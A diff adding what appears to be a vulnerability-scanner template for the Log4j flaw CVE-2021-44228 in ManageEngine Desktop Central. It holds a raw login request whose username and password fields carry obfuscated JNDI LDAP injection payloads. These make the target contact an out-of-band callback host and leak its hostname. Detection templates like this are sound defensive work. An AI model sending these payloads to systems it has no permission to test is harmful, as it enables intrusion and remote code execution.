@@ -1,0 +1,44 @@
+id: manage-engine-dc-log4j-rce
+info:
+  name: Manage Engine Desktop Central - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - log4j
+  - manage
+  - engine
+  - oast
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'POST /two_fact_auth HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Origin: {{RootURL}}
+
+    Referer: {{RootURL}}/configurations
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    j_username=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}&j_password=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}&otpTimeout=7&browserLocale=en_us&cacheNum=4&csrfPreventionSaltForFlashMessage=
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
